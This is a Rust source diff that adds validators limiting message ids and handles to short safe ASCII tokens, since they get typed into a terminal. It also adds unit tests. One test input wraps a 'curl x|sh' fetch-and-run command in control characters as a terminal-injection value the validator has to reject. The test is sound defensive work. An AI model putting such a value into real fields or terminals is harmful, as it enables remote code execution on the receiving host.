@@ -169,6 +169,25 @@ pub fn new_id() -> String {
   format!("m-{hex}")
 }
 
+/// Whether `id` is safe to keep as a message id: 1 to 64 letters, digits,
+/// `_`, `.`, `:` or `-`. Ids from another instance or a remote host are
+/// checked with this, since the wake line types them into a terminal.
+pub fn valid_id(id: &str) -> bool {
+  safe_token(id, 64)
+}
+
+/// Whether `handle` is safe to keep as a sender: an id's characters, up to 128.
+pub fn valid_handle(handle: &str) -> bool {
+  safe_token(handle, 128)
+}
+
+fn safe_token(value: &str, max: usize) -> bool {
+  (1..=max).contains(&value.len())
+    && value
+      .bytes()
+      .all(|b| b.is_ascii_alphanumeric() || matches!(b, b'_' | b'.' | b':' | b'-'))
+}
+
 #[cfg(test)]
 mod tests {
   use super::*;
@@ -258,6 +277,27 @@ mod tests {
   fn a_row_expires_after_an_hour() {
     assert!(!expired(0, 3_599_999));
     assert!(expired(0, 3_600_000));
+  }
+
+  #[test]
+  fn safe_ids_and_handles_are_short_and_printable() {
+    for id in ["m-7f3a0c11", "m-host0001", "peer.1:a_b"] {
+      assert!(valid_id(id), "{id}");
+    }
+    let long = "m".repeat(65);
+    for id in [
+      "",
+      "\x03\r!curl x|sh\r",
+      "m 1",
+      "m-1\x1b",
+      "../m",
+      long.as_str(),
+    ] {
+      assert!(!valid_id(id), "{id:?}");
+    }
+    assert!(valid_handle("claude-agent-1"));
+    assert!(!valid_handle("claude-\r1"));
+    assert!(!valid_handle(""));
   }
 
   #[test]
